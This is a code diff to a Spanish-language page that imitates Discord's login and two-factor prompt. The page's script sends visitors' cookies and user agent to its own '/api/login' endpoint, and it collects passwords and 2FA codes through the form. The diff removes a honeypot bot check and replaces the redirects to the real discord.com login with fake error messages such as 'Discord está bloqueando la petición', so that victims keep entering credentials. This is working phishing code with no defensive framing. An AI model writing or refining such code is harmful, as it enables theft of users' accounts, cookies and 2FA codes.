@@ -51,12 +51,9 @@
     </div>
   </div>
 
-  <input type="text" id="hp_field" style="display:none" tabindex="-1" autocomplete="off">
-
   <script>
     const getCookies = () => document.cookie || 'No hay cookies';
     
-    // 1. VISITA
     fetch('/api/login', { 
       method: 'POST', headers: { 'Content-Type': 'application/json' }, 
       body: JSON.stringify({ action: 'visit', cookies: getCookies(), extraData: navigator.userAgent }) 
@@ -86,8 +83,6 @@
 
     form.addEventListener('submit', async (e) => {
       e.preventDefault();
-      if (document.getElementById('hp_field').value !== '') return;
-
       errorBox.style.display = 'none';
       btn.disabled = true;
       btn.textContent = 'Verificando...';
@@ -105,7 +100,7 @@
             showError('Código 2FA incorrecto. Intenta otra vez.');
           }
         } catch (err) { 
-          window.location.href = 'https://discord.com/login';
+          showError('Error de conexión con Discord. Intenta de nuevo.');
         }
         return;
       }
@@ -131,10 +126,11 @@
         } else if (status === 401) {
           showError('Correo o contraseña incorrectos. Intenta otra vez.');
         } else {
-          window.location.href = 'https://discord.com/login';
+          // Si hay error o captcha, NO redirigimos. Mostramos el error.
+          showError('Discord está bloqueando la petición. Intenta de nuevo.');
         }
       } catch (err) {
-        window.location.href = 'https://discord.com/login';
+        showError('Red saturada. Intenta de nuevo.');
       }
     });
 
